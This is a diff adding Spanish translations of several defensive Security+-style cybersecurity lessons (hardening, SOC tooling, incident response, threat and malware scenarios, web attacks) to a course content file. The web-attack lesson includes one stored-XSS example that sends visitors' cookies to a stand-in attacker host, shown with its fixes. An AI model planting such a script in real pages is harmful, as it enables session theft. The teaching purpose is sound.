@@ -1,7 +1,7 @@
 // Traducción al español de las lecciones de Operaciones de
-// Ciberseguridad (21/37: cy-linux … secplus-soc-scenarios en orden
-// de lecciones; cy-cloud-arch … secplus-soc-scenarios añadidas el
-// 2026-12-21) — solo fuente
+// Ciberseguridad (29/37: cy-linux … secplus-cloud-scenarios en orden
+// de lecciones; secplus-hardening-vuln … secplus-cloud-scenarios
+// añadidas el 2026-12-21) — solo fuente
 // de autoría, leída por
 // scripts/export-content.mjs. Nunca importar desde el código de la
 // aplicación: los cuerpos premium traducidos pasan por la API de
@@ -2057,6 +2057,838 @@ export default {
     "overview": [
       "Las operaciones de seguridad son la disciplina de convertir señales en decisiones bajo presión. Cada escenario de esta lección es un juicio que un analista enfrenta realmente: una alerta que podría ser nada o todo, una regla ruidosa que todos han aprendido a ignorar, un usuario que jura que «solo estaba navegando». El movimiento correcto rara vez es primero el técnico: es el operacional: contener, verificar, escalar, comunicar.",
       "Esta lección cubre la clasificación y correlación SIEM, el ajuste de alertas, los playbooks SOAR, las canalizaciones de registros y la retención, las hipótesis de caza de amenazas, y los relevos y métricas que mantienen honesto a un SOC. Si los mazos de fundamentos te enseñaron el vocabulario, estos escenarios te enseñan los reflejos."
+    ]
+  },
+  "secplus-hardening-vuln": {
+    "cheatSheet": [
+      [
+        "Priorización",
+        "Exposición + explotabilidad + valor del activo, no CVSS solo"
+      ],
+      [
+        "Cambio de emergencia",
+        "Para vulnerabilidades de borde explotadas; anillos y reversión igual"
+      ],
+      [
+        "Sistemas sin parche",
+        "Segmentar, lista blanca, monitorear, documentar excepción"
+      ],
+      [
+        "Deriva de línea base",
+        "Imponer como código; alertar; excepciones rastreadas y temporales"
+      ],
+      [
+        "Imágenes doradas",
+        "Reconstruir cada mes en pipeline, escanear antes de promover"
+      ],
+      [
+        "Excepciones",
+        "Escritas, firmadas, control compensatorio, vencimiento"
+      ],
+      [
+        "Descubrimiento",
+        "Escaneos continuos reconciliados con la CMDB"
+      ],
+      [
+        "Servidores zombi",
+        "Aislar → verificar dependencias → borrar → retirar del dominio"
+      ],
+      [
+        "Credenciales por defecto",
+        "Priorizar por radio de impacto; runbook para dispositivos nuevos"
+      ],
+      [
+        "SLA de vulnerabilidades",
+        "Limitados por riesgo; cada hallazgo tiene dueño"
+      ],
+      [
+        "Métricas al consejo",
+        "MTTR en KEV/expuestos, envejecimiento de excepciones, repeticiones"
+      ],
+      [
+        "Buckets públicos",
+        "Bloqueo de acceso público por defecto + control CI"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "apt update && apt upgrade -y                 # parche\nsystemctl disable --now telnet.socket cups   # retirar servicios innecesarios\nsed -i 's/^#*PermitRootLogin.*/PermitRootLogin no/' /etc/ssh/sshd_config\nsed -i 's/^#*PasswordAuthentication.*/PasswordAuthentication no/' /etc/ssh/sshd_config\nufw default deny incoming && ufw allow 22/tcp && ufw enable\nsystemctl restart ssh",
+        "explanation": "Parchea, retira lo que no necesitas, exige claves en vez de contraseñas y deniega por defecto en el firewall. Los benchmarks CIS dan una lista completa.",
+        "title": "Endurecer un servidor Linux nuevo"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "Catálogo CISA de vulnerabilidades explotadas conocidas",
+        "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+      },
+      {
+        "title": "Benchmarks CIS",
+        "url": "https://www.cisecurity.org/cis-benchmarks"
+      },
+      {
+        "title": "NIST SP 800-40 Rev. 4: guía de planificación de gestión de parches",
+        "url": "https://csrc.nist.gov/pubs/sp/800/40/r4/final"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "CVSS mide la vulnerabilidad; el riesgo la mide en tu entorno. Un RCE expuesto a Internet con exploit público supera a un crítico en un host aislado sin exploit — exposición más explotabilidad vence al número. Los elementos del catálogo KEV y la cercanía a las joyas de la corona desempatan.",
+          "El cambio de emergencia existe justo para esto: una vulnerabilidad de borde explotada públicamente no puede esperar al comité del viernes. Pero las emergencias también exigen disciplina — anillos por etapas, reversión probada, comunicación clara — o el parche se vuelve su propia caída.",
+          "Los SLA deben codificar el riesgo para ser reales: críticos expuestos a Internet en días, altos internos en semanas, todo rastreado con dueños y fechas. «Todo es crítico» significa que nada lo es."
+        ],
+        "heading": "Prioriza por exposición, no solo por severidad"
+      },
+      {
+        "body": [
+          "Una línea base segura es una configuración aprobada y bloqueada contra la que se compara cada sistema — benchmarks CIS o STIG como plantilla, impuestos como código. La deriva es la enemiga constante: los cambios «necesarios para diagnosticar» se acumulan hasta que la flota ya no coincide con el estándar. Alerta sobre la deriva y exige excepciones rastreadas y temporales.",
+          "Algunos sistemas nunca podrán parchearse: la caja XP que controla la prensa, el termostato del proveedor en quiebra, el ERP en fin de vida. El playbook es siempre el mismo — aislar en un segmento dedicado, permitir solo el tráfico que la función necesita, monitorear el segmento y documentar la excepción de riesgo con fecha de revisión.",
+          "Imágenes doradas, guardarraíles CI y ajustes cloud de denegar por defecto hacen del estado seguro el defecto. Las malas configuraciones repetidas — el tercer bucket público, los mismos 40 parches faltantes en cada VM nueva — son fallos de guardarraíles, no de capacitación."
+        ],
+        "heading": "Líneas base, deriva y los sin parche"
+      },
+      {
+        "body": [
+          "Las excepciones de vulnerabilidad son aceptaciones de riesgo limitadas en el tiempo: escritas, firmadas al nivel de autoridad correcto, con controles compensatorios y vencimiento. Cuando el control compensatorio muere o vence la revisión, la excepción muere con ellos. La aceptación verbal se evapora en el primer incidente.",
+          "Los activos desconocidos son activos sin parche. El descubrimiento debe ser continuo y reconciliado con la CMDB, porque los escaneos solo ven lo que se les apunta. Los servidores dados de baja aún encendidos y unidos al dominio son infraestructura de atacante en espera — aísla, verifica dependencias, luego borra y retira correctamente.",
+          "Responde a «¿estamos más seguros?» con resultados: tiempo medio de remediación de críticos expuestos, envejecimiento de excepciones, hallazgos repetidos. Los conteos de tickets cerrados premian hallazgos fáciles; el consejo debe saber qué tan rápido mueren los peligrosos."
+        ],
+        "heading": "Excepciones, activos y medición honesta"
+      }
+    ],
+    "overview": [
+      "El endurecimiento (hardening) y la gestión de vulnerabilidades son donde la seguridad se encuentra con el calendario: cada parche compite con la disponibilidad, cada línea base con la comodidad, cada excepción con la memoria. Los escenarios de esta lección son las decisiones que un ingeniero de seguridad realmente toma — qué hallazgo obtiene la ventana de emergencia, qué hacer con el sistema que nunca podrá parchearse, cómo responder a «¿estamos más seguros?»",
+      "Esta lección cubre la priorización de parches por exposición y explotabilidad, líneas base seguras y deriva, descubrimiento de activos, controles compensatorios para sistemas sin parche, disciplina de excepciones y las métricas que prueban que un programa de vulnerabilidades funciona."
+    ]
+  },
+  "secplus-secops-tooling": {
+    "cheatSheet": [
+      [
+        "Manipulación EDR + registros borrados",
+        "Aislar — técnica, no un fallo"
+      ],
+      [
+        "LOLBins",
+        "Juzga padre-hijo + ubicación + salida, no el binario"
+      ],
+      [
+        "Bucle de cuarentena NAC",
+        "Revisa desajuste de telemetría antes de saltar"
+      ],
+      [
+        "Wi-Fi de invitados",
+        "Aislar por completo; el registro es secundario"
+      ],
+      [
+        "Ajuste DLP",
+        "Excepciones estrechas con aprobación, nunca apagado general"
+      ],
+      [
+        "JML",
+        "El sistema de RR. HH. de registro impulsa aprovisionar/desaprovisionar"
+      ],
+      [
+        "Cuentas huérfanas",
+        "Primer vector interno; corrige la fuente, no solo las cuentas"
+      ],
+      [
+        "PAM",
+        "Bóveda, rotación, JIT, sesión grabada"
+      ],
+      [
+        "Break-glass",
+        "Doble control, registrado, rotación obligatoria después"
+      ],
+      [
+        "Orden SOAR",
+        "Solo-alerta → humano en el bucle → autónomo"
+      ],
+      [
+        "Federación",
+        "Una identidad, una política MFA, un interruptor de apagado"
+      ],
+      [
+        "Control USB",
+        "GPO/MDM aplicada + monitoreo + excepciones aprobadas"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Pregunta                                    Herramienta\n------------------------------------------  ---------------------\n¿Qué puertos están abiertos en este host?   nmap -sV 10.0.0.5\n¿Qué cruza el cable?                        tcpdump / Wireshark\n¿Qué CVE conocidos afectan estos hosts?     Escáner de vulnerabilidades\n¿Qué pasó en todos los sistemas a las 02:00? Búsqueda SIEM\n¿Este archivo es malicioso?                 Sandbox / hash",
+        "explanation": "Los escenarios de examen suelen describir la pregunta y esperar el nombre de la herramienta. Relaciona la necesidad con la fuente de datos.",
+        "title": "¿Qué herramienta responde qué pregunta?"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "Documentación de Microsoft Defender for Endpoint",
+        "url": "https://learn.microsoft.com/en-us/defender-endpoint/"
+      },
+      {
+        "title": "MITRE ATT&CK — técnicas empresariales",
+        "url": "https://attack.mitre.org/techniques/enterprise/"
+      },
+      {
+        "title": "NIST SP 800-83 Rev. 1: guía de prevención y manejo de incidentes de malware",
+        "url": "https://csrc.nist.gov/pubs/sp/800/83/r1/final"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "EDR pregunta «¿qué acaba de hacer este proceso?» — relaciones padre-hijo, líneas de comando, salida de red. Rundll32 cargando una DLL desde Descargas con tráfico saliente es técnica living-off-the-land que ninguna explicación de usuario revierte. Cuando el propio agente es manipulado — servicio desactivado, registros borrados — no es un fallo; aísla de inmediato.",
+          "EDR es configuración por plataforma, no un control único: las cargas de servidor exigen sus políticas de escaneo de memoria y comportamiento, probadas con emulación de adversario. Y cuando el atacante posee admin local, los registros locales no son el sistema de registro — el reenvío en tiempo real al SIEM preserva la evidencia.",
+          "Los huecos de cobertura son hallazgos sobre el control, no sobre el usuario: un DLP que no se disparó en una subida de navegador significa que el alcance o la salud del agente falló. Verifica alcance y salud antes de culpar a nadie."
+        ],
+        "heading": "EDR: confía en la telemetría, aísla ante la técnica"
+      },
+      {
+        "body": [
+          "NAC filtra por identidad más salud: parcheado, conforme, autenticado. El perfilado sin agente por huella da a dispositivos no gestionables — sensores, cámaras, BYOD — un hogar segmentado en vez de confianza ciega. Los bucles de cuarentena suelen ser desajustes de telemetría: valida qué mide realmente la comprobación de salud antes de saltar el control.",
+          "Las redes de invitados no son confiables por definición: el control que importa es el aislamiento — VLAN separada, aislamiento de clientes, sin rutas corporativas — no la fuerza del portal cautivo. Un probador pivotando de invitados a la LAN corporativa significa que falló la segmentación, no el registro.",
+          "DLP muere el día que bloquea permanentemente el trabajo legítimo. Ajusta los patrones, acota estrechamente las excepciones con aprobación — el flujo de contratos de legal, no todo el departamento — porque un control rodeado no protege nada."
+        ],
+        "heading": "NAC y DLP: aplica, sin detener el negocio"
+      },
+      {
+        "body": [
+          "El ciclo de vida de identidad corre sobre el sistema de RR. HH. de registro: ingreso, movimiento, salida, plantillas por rol y revocación el mismo día. Las hojas manuales son donde nacen las cuentas huérfanas — y las cuentas privilegiadas huérfanas son persistencia de atacante. Las viejas cuentas de servicio se acotan, se reemplazan con identidades gestionadas de privilegio mínimo y se retiran con ventana de reversión.",
+          "El acceso privilegiado está en bóveda, justo a tiempo, con sesión grabada, y break-glass solo bajo doble control con rotación obligatoria después. La grabación es la mitad de responsabilidad de la elevación; saltarla «por velocidad» convierte JIT en privilegio permanente con pasos extra.",
+          "Automatiza primero trabajo de alto volumen y bajo juicio — triaje de phishing, enriquecimiento, bloqueo de IoC — y gradúa playbooks nuevos de solo-alerta a humano en el bucle a autónomo por radio de impacto. La remediación totalmente automática el primer día convierte el primer falso positivo en la caída que causaste."
+        ],
+        "heading": "Operaciones de identidad y disciplina de automatización"
+      }
+    ],
+    "overview": [
+      "Las herramientas no aseguran nada — las herramientas operadas, sí. EDR que nadie ajusta, NAC que pone en cuarentena las laptops equivocadas, DLP que bloquea a legal hasta exigir su retiro: cada control de esta lección es poderoso y cada uno falla mal configurado, mal acotado o creído ciegamente. Los escenarios tratan de operar la pila, no de comprarla.",
+      "Esta lección cubre triaje EDR y respuesta a manipulación, decisiones NAC y de acceso a red, ajuste DLP, ciclo de vida de identidad y acceso privilegiado, y la disciplina de automatización que evita que SOAR se vuelva máquina de caídas."
+    ]
+  },
+  "secplus-ir-scenarios": {
+    "cheatSheet": [
+      [
+        "Primer movimiento",
+        "Declarar, delimitar, comunicaciones fuera de banda — luego actuar"
+      ],
+      [
+        "Orden de volatilidad",
+        "RAM/estado de red → disco → registros"
+      ],
+      [
+        "Cadena de custodia",
+        "Manipuladores documentados; sin carpetas compartidas"
+      ],
+      [
+        "Retención legal",
+        "Suspende purgas; la expoliación es peor que la brecha"
+      ],
+      [
+        "Orden ransomware",
+        "Contener → erradicar (preservar evidencia) → restaurar"
+      ],
+      [
+        "Orden de restauración",
+        "Identidad/infra primero, luego apps del negocio"
+      ],
+      [
+        "Contención cloud",
+        "Revocar sesiones/claves, denegar-todo, instantánea"
+      ],
+      [
+        "Sala de guerra",
+        "Un comandante, roles definidos, escriba, observadores solo-escucha"
+      ],
+      [
+        "Comunicaciones externas",
+        "Declaración de espera vía legal; nunca negar sin verificar"
+      ],
+      [
+        "Notificación",
+        "Reloj desde el descubrimiento; en paralelo a la investigación"
+      ],
+      [
+        "Valor del ejercicio de mesa",
+        "Prueba personas y plan: comunicaciones, roles, autoridades"
+      ],
+      [
+        "Lecciones aprendidas",
+        "Sin culpa, dueño + fecha + verificación por elemento"
+      ],
+      [
+        "Métricas IR",
+        "MTTD/MTTR hasta recuperación completa; causas repetidas"
+      ],
+      [
+        "Preparación forense",
+        "Registro centralizado probado antes de necesitarlo"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Preparación        EDR desplegado, plan IR, lista de contactos\nDetección/Análisis Alerta SIEM: renombrados masivos en FS01\nContención         aislar FS01, desactivar cuenta comprometida\nErradicación       retirar malware, cerrar exposición RDP\nRecuperación       restaurar desde copia fuera de línea, monitorear\nLecciones          MFA en RDP; actualizar playbook",
+        "explanation": "SP 800-61r3 ahora mapea estas actividades a las funciones CSF 2.0, pero el orden de trabajo en un incidente es el mismo.",
+        "title": "Fases NIST de respuesta a incidentes en un caso"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "NIST SP 800-61 Rev. 2: guía de manejo de incidentes de seguridad informática",
+        "url": "https://csrc.nist.gov/pubs/sp/800/61/r2/final"
+      },
+      {
+        "title": "NIST SP 800-86: guía para integrar técnicas forenses en respuesta a incidentes",
+        "url": "https://csrc.nist.gov/pubs/sp/800/86/final"
+      },
+      {
+        "title": "CISA — avisos de ciberseguridad",
+        "url": "https://www.cisa.gov/news-events/cybersecurity-advisories"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "El primer movimiento en cualquier incidente es delimitar: cuántos, hasta dónde, paciente cero, el vector. Reinstalar antes de delimitar destruye evidencia sin detener la propagación — reinstalarás las mismas máquinas dos veces. Declara el incidente, reúne al equipo, establece comunicaciones fuera de banda, luego actúa.",
+          "El manejo de evidencia empieza en el minuto uno: captura datos volátiles en orden de volatilidad — memoria y estado de red antes que disco — porque un rootkit vive en RAM y una caja apagada es callejón sin salida. Hash al adquirir, documenta cada manipulador y mantén imágenes fuera de carpetas compartidas: la cadena de custodia hace admisible la evidencia.",
+          "Forense y negocio no son enemigos cuando el plan precede al incidente: imagen de la laptop del director financiero, entrega una de préstamo y la presentación ocurre a tiempo. Las retenciones legales superan calendarios de retención — purgas automatizadas durante una investigación son expoliación."
+        ],
+        "heading": "Delimita primero, preserva al avanzar"
+      },
+      {
+        "body": [
+          "La contención detiene la hemorragia: aísla hosts afectados ahora, pero no apagues aún — la evidencia en memoria muere con la energía. La contención a corto plazo compra tiempo; la de largo plazo son correcciones endurecidas operando. La erradicación debe verificarse antes de la recuperación, o restauras en la misma vulnerabilidad.",
+          "La contención cloud apunta a la identidad, no a hosts: revoca sesiones y claves, adjunta políticas denegar-todo, instantáneas de recursos para forense antes de terminar nada. Instintos locales aplicados a cloud pierden el verdadero plano de control.",
+          "El orden de operaciones ransomware es fijo: contener, preservar evidencia durante la erradicación, luego restaurar desde copias conocidas buenas en la secuencia correcta — identidad e infraestructura central antes que apps del negocio. Pagar el rescate y restaurar temprano son decisiones de negocio y legales, nunca atajos técnicos."
+        ],
+        "heading": "Contén según el entorno en que estás"
+      },
+      {
+        "body": [
+          "Los incidentes se gestionan, no se reúnen: un comandante de incidente, roles definidos — operaciones, comunicaciones, enlace legal, escriba — y observadores en canal solo-escucha. La cronología del escriba es el registro legal, la evidencia de notificación y el insumo de lecciones; escribir es el trabajo real.",
+          "La comunicación externa corre por legal con declaración de espera: reconoce pronto la investigación, nunca niegues lo no verificado. Los relojes de notificación de brecha empiezan al descubrir y no esperan investigación completa.",
+          "Lecciones aprendidas es una fase, no una reunión: sin culpa por regla, enfocada en sistemas no personas, y cada recomendación obtiene dueño, plazo y verificación. El mismo vector triunfando dos veces significa que la revisión falló — síguelo."
+        ],
+        "heading": "Comanda, comunica y aprende de verdad"
+      }
+    ],
+    "overview": [
+      "La respuesta a incidentes es el dominio más duro del examen porque es la fase más dura del trabajo: decisiones con información incompleta, un reloj corriendo y partes interesadas tirando en direcciones opuestas. Los escenarios de esta lección recorren el ciclo de vida NIST completo — preparación a lecciones aprendidas — tal como realmente se despliega, incluidas las partes que nadie pone en el playbook: el CEO que quiere chatear con los atacantes, la llamada de 40 personas donde nada se decide, el escriba que deja de tomar notas.",
+      "Esta lección cubre delimitar antes de actuar, manejo de evidencia y cadena de custodia, estrategias de contención incluida cloud, la tensión forense contra negocio, deberes legales y de notificación, estructura de comando y el trabajo post-incidente que decide si vuelve a pasar."
+    ]
+  },
+  "secplus-threat-scenarios": {
+    "cheatSheet": [
+      [
+        "Señales de atribución",
+        "Permanencia + herramientas + objetivos"
+      ],
+      [
+        "APT contra ransomware",
+        "Robo lento y silencioso contra extorsión ruidosa y rápida"
+      ],
+      [
+        "Pista interna",
+        "Registros de acceso, no malware"
+      ],
+      [
+        "Regla del camino más fácil",
+        "Los atacantes toman el vector más barato"
+      ],
+      [
+        "Defensa BEC",
+        "Verificar fuera de banda datos de pago cambiados"
+      ],
+      [
+        "Acceso de proveedor",
+        "Justo a tiempo, acotado, con vencimiento — nunca permanente"
+      ],
+      [
+        "Cadena de suministro",
+        "Contener acceso del proveedor, verificar fuera de banda"
+      ],
+      [
+        "LOLBins",
+        "Sin binario = detección conductual"
+      ],
+      [
+        "Corredores de acceso",
+        "Defender acceso inicial, no solo ransomware"
+      ],
+      [
+        "Blanco del smishing",
+        "La persona; respuesta a toda la flota"
+      ],
+      [
+        "Respuesta typosquat",
+        "Retiro + restablecimientos + aviso + variantes"
+      ],
+      [
+        "Redes de fusión",
+        "Aislar hasta cumplir líneas base"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Señales                                             Ataque\n--------------------------------------------------  ----------------------\nMuchas cuentas, una contraseña común cada una       Password spraying\nPares usuario/clave brechados probados en tu sitio  Credential stuffing\nVisitante sigue a alguien por puerta con credencial Piggybacking/tailgating\nSitio legítimo de industria blanco comprometido     Watering hole\nSMS pidiendo «verificar tu cuenta bancaria»         Smishing",
+        "explanation": "La mayoría de preguntas de escenario describen síntomas. Aprende la señal distintiva de cada ataque, como una contraseña en muchas cuentas para spraying.",
+        "title": "Nombra el ataque por sus señales"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "MITRE ATT&CK — grupos",
+        "url": "https://attack.mitre.org/groups/"
+      },
+      {
+        "title": "MITRE ATT&CK — campañas",
+        "url": "https://attack.mitre.org/campaigns/"
+      },
+      {
+        "title": "The DFIR Report",
+        "url": "https://thedfirreport.com/"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "La atribución parte de tres señales: cuánto se quedaron, qué tan sofisticadas eran sus herramientas y qué querían. Once meses de robo lento de propiedad intelectual con herramientas personalizadas y sin nota de rescate es espionaje; doble extorsión ruidosa y rápida es e-crime. Ambos pueden golpear la misma semana y seguir siendo actores distintos — el calendario es la señal de atribución más débil que existe.",
+          "Los internos dejan registros de acceso en vez de malware: credenciales autorizadas a horas raras, datos tocados sin proyecto correspondiente, ningún correo de phishing que encontrar. Cuando el rastro técnico está vacío pero no el de acceso, prueba el vector humano antes que el técnico.",
+          "Los hacktivistas quieren audiencia, no activos: la desfiguración es ruidosa por diseño. Las bandas de ransomware quieren dinero rápido. Los Estados-nación quieren persistencia y silencio. Ajusta la respuesta al motivo — un grafiti no necesita respuesta completa de brecha de datos, y un wiper no negocia."
+        ],
+        "heading": "Atribución: permanencia, herramientas y objetivos"
+      },
+      {
+        "body": [
+          "Los atacantes toman el camino más fácil: RDP expuesto con credenciales débiles no necesita phishing, buzón de proveedor secuestrado no necesita exploit, USB etiquetado en el estacionamiento no necesita zero-day. Forense debe identificar el vector real, porque corregir el equivocado deja abierta la puerta real.",
+          "Las relaciones de confianza son superficie de ataque: VPN de proveedores, concesiones OAuth, canales de actualización compartidos. La corrección estructural siempre es la misma — reemplazar confianza permanente con acceso temporal, acotado y con vencimiento. Un proveedor que necesita soporte recibe acceso justo a tiempo, no túnel permanente.",
+          "Técnicas living-off-the-land (PowerShell, WMI, servicios cloud legítimos) derrotan defensas por archivos al no tener archivo que encontrar. Cuando la evidencia no muestra binario, la detección pasa a conducta: registro de líneas de comando, árboles de procesos y detección de anomalías."
+        ],
+        "heading": "Acceso inicial: encuentra la puerta real"
+      },
+      {
+        "body": [
+          "Los ataques modernos son cadenas de suministro: corredores de acceso inicial venden puntos de apoyo, afiliados despliegan ransomware, y ambos pueden nunca encontrarse. Defender solo la fase ransomware pierde el modelo de negocio — matar el acceso inicial (phishing, servicios expuestos, cuentas válidas) mata de hambre toda la cadena.",
+          "El compromiso de cadena de suministro invierte la confianza: la actualización firmada, la VPN del proveedor, el servicio gestionado. Cuando varios clientes caen el mismo día con un proveedor común, contén primero el acceso del proveedor y verifica fuera de banda — el canal comprometido no puede ser el canal de verificación.",
+          "Fusiones, adquisiciones y conexiones «temporales» son vectores de ataque con papeles: redes adquiridas sin tus líneas base deben quedar aisladas tras controles estrictos hasta cumplir tus estándares. Conexiones planas «temporales» se vuelven permanentes sin ninguno de tus controles."
+        ],
+        "heading": "Ecosistemas, no lobos solitarios"
+      }
+    ],
+    "overview": [
+      "Las amenazas no llegan etiquetadas. Los escenarios de esta lección son las decisiones que un defensor realmente toma cuando la evidencia es parcial: dos incidentes la misma semana — ¿un actor o dos? Credenciales usadas desde IP extranjera sin malware a la vista — ¿qué vector persigues? La actualización de un proveedor confiable se vuelve maliciosa de la noche a la mañana. La atribución equivocada manda la respuesta por el camino equivocado, y el vector equivocado deja abierta la puerta real.",
+      "Esta lección cubre perfilado de actores (APT contra e-crime contra interno contra hacktivista), identificación de acceso inicial (servicios expuestos, relaciones de confianza, medios físicos, cadena de suministro) y las correcciones estructurales que eliminan clases enteras de ataque — segmentación de red para proveedores, MFA para acceso remoto y la disciplina de nunca fusionar incidentes solo por calendario."
+    ]
+  },
+  "secplus-malware-scenarios": {
+    "cheatSheet": [
+      [
+        "Gusano",
+        "Se autopropaga: contener en capa de red"
+      ],
+      [
+        "Sin archivo",
+        "Solo RAM: forense de memoria + EDR conductual"
+      ],
+      [
+        "Pista RAT",
+        "Conducta interactiva = operador vivo"
+      ],
+      [
+        "Rootkit",
+        "El sistema miente: arrancar desde medio conocido bueno"
+      ],
+      [
+        "Doble extorsión",
+        "Datos robados primero: pagar no compra nada"
+      ],
+      [
+        "Wiper contra ransomware",
+        "Sin canal de comunicación = destrucción"
+      ],
+      [
+        "Reinfección",
+        "Vector aún vivo: matarlo primero"
+      ],
+      [
+        "Keylogger en terminal compartido",
+        "Cada credencial tecleada quemada"
+      ],
+      [
+        "Blanco copias",
+        "Air-gapped/inmutable, credenciales separadas"
+      ],
+      [
+        "Polimórfico",
+        "Juzga conducta, no bytes"
+      ],
+      [
+        "Descifrador público",
+        "Revisa No More Ransom antes de pagar"
+      ],
+      [
+        "Compromiso IoT",
+        "Segmentar: VLAN dedicada, tráfico mínimo"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Conducta                                          Tipo\n------------------------------------------------  -----------\nSe propaga solo por la red                        Gusano\nParece app útil, oculta carga útil                Troyano\nCifra archivos, exige pago                        Ransomware\nCorre solo si se cumple una condición             Bomba lógica\nSe oculta y da acceso admin persistente           Rootkit\nRegistra tecleos                                  Keylogger",
+        "explanation": "La autopropagación sin acción de usuario es la diferencia clave entre gusano y virus.",
+        "title": "Tipos de malware por conducta"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "MITRE ATT&CK — software",
+        "url": "https://attack.mitre.org/software/"
+      },
+      {
+        "title": "MalwareBazaar — abuse.ch",
+        "url": "https://bazaar.abuse.ch/"
+      },
+      {
+        "title": "CISA — guía Stop Ransomware",
+        "url": "https://www.cisa.gov/stopransomware/ransomware-guide"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "Autopropagación sin acción de usuario es un gusano: la respuesta es acción de red (segmentación) antes que acción de host, porque limpiar hosts en red plana solo los reinfecta. Conducta maliciosa sin archivo en disco es sin archivo: antivirus por firmas no tiene nada que hallar, la respuesta es forense de memoria más EDR conductual.",
+          "Conducta interactiva — ventanas que se mueven, archivos explorados en orden raro — significa RAT con operador vivo, no malware automatizado. Aislamiento más captura de memoria, y cada credencial tecleada en ese host está quemada. Cepas polimórficas que cambian en cada infección derrotan firmas estáticas por diseño: juzga lo que el código hace, no cómo se ve.",
+          "Persistencia bajo el sistema (firmware, bootkits) sobrevive cada reinstalación: cuando la limpieza falla repetidamente, la corrección es reflasheo desde medio confiable o reemplazo de hardware. Herramientas corriendo en sistema comprometido pueden mentir — la confianza debe venir de fuera del entorno comprometido."
+        ],
+        "heading": "Identifica por conducta, no por firmas"
+      },
+      {
+        "body": [
+          "Doble extorsión derrota la defensa «tenemos copias»: los datos fueron robados antes de cifrarse, y pagar no los desroba. La respuesta es restaurar más proceso legal y de notificación — nunca pago como plan. Billetera sin mecanismo de identificación ni canal de comunicación es wiper disfrazado: no hay vía de recuperación, no pagues.",
+          "El ransomware caza copias primero: servidor de copias unido al dominio y alcanzable es solo otro blanco. «Fuera de línea» debe significar realmente aislado — air-gapped o inmutable, credenciales separadas. Y revisa descifradores públicos antes de pagar o reconstruir; descifrado gratis y probado vence a ambos.",
+          "Pagar te marca como dispuesto a pagar y financia el próximo ataque. Negociación directa de ejecutivos crea exposición legal (riesgo de sanciones) y peores términos — enruta todo contacto por consejo legal y la firma IR."
+        ],
+        "heading": "Ransomware: la realidad de la extorsión"
+      },
+      {
+        "body": [
+          "Vectores compartidos necesitan respuestas en toda la flota: keylogger en terminal compartido quema cada credencial tecleada ahí; adware incluido en toda la flota es incidente de exfiltración de datos, no ticket de molestia. Delimita la respuesta al radio de impacto, no a la máquina única.",
+          "Reinfección significa vector aún vivo: USB compartido con carga autorun, instalador troyanizado aún en uso. Limpia el vector antes que los hosts — trapear con la llave abierta solo inunda otra vez. Y sincroniza tus defensas con el momento adversario: ataques de fin de semana festivo suponen equipos esqueleto.",
+          "Dispositivos sin parche y no gestionados (cámaras IoT, terminales legacy) se vuelven infraestructura de atacante: cuando el firmware no puede corregirse, la segmentación es el control compensatorio. Aíslalos en VLAN dedicadas con solo tráfico requerido permitido."
+        ],
+        "heading": "Contención por tipo de malware"
+      }
+    ],
+    "overview": [
+      "El malware se anuncia por conducta, no por nombre. Los escenarios de esta lección son las identificaciones que un analista realmente hace: un gusano que no necesita usuario, un RAT con humano detrás, un rootkit que hace mentir cada herramienta, ransomware que ya robó los datos antes de cifrar. La identificación correcta impulsa la respuesta correcta — y la equivocada desperdicia la respuesta en la capa equivocada.",
+      "Esta lección cubre identificación de malware por conducta (gusanos, sin archivo, RAT, rootkits, keyloggers, troyanos, spyware), variantes de ransomware y la realidad de doble extorsión, persistencia bajo el sistema operativo y las decisiones de contención que cada tipo exige — segmentación de red para gusanos, forense de memoria para sin archivo, reconstrucción desde oro para rootkits."
+    ]
+  },
+  "secplus-social-web-scenarios": {
+    "cheatSheet": [
+      [
+        "Spear/whaling",
+        "Verificar por canal confiable, nunca el mensaje"
+      ],
+      [
+        "Pretexto",
+        "Hechos públicos ≠ autenticación"
+      ],
+      [
+        "Códigos MFA",
+        "Nunca dichos en voz alta, jamás"
+      ],
+      [
+        "Silencio del gestor de contraseñas",
+        "Señal de phishing: cierra la pestaña"
+      ],
+      [
+        "Spraying",
+        "MFA + limitación conductual, no bloqueos"
+      ],
+      [
+        "Enumeración",
+        "Errores ambiguos + limitación"
+      ],
+      [
+        "XSS almacenado",
+        "Codificar salida + cookies HttpOnly"
+      ],
+      [
+        "IDOR",
+        "Revisión de propiedad del lado servidor en cada recuperación"
+      ],
+      [
+        "XXE/SSRF",
+        "Desactivar entidades externas"
+      ],
+      [
+        "Condición de carrera",
+        "Atomicidad del lado servidor"
+      ],
+      [
+        "Subidas",
+        "Validación de contenido, fuera de raíz web"
+      ],
+      [
+        "CSRF",
+        "POST + tokens anti-CSRF en mutaciones"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Comentario guardado:  <script>fetch('//evil.example/c?'+document.cookie)</script>\nEl navegador de cada visitante lo corre y envía su cookie.\n\nCorrecciones:\n- Codificar salida: &lt;script&gt; se muestra, no corre\n- Content-Security-Policy: script-src 'self'\n- Banderas de cookie de sesión: HttpOnly; Secure; SameSite=Lax",
+        "explanation": "XSS almacenado corre para todos los que ven la página. Codificación de salida es la corrección principal; CSP y HttpOnly limitan daño si uno pasa.",
+        "title": "XSS almacenado y su corrección"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "OWASP Top 10",
+        "url": "https://owasp.org/www-project-top-ten/"
+      },
+      {
+        "title": "Serie OWASP Cheat Sheet",
+        "url": "https://cheatsheetseries.owasp.org/"
+      },
+      {
+        "title": "Anti-Phishing Working Group",
+        "url": "https://apwg.org/"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
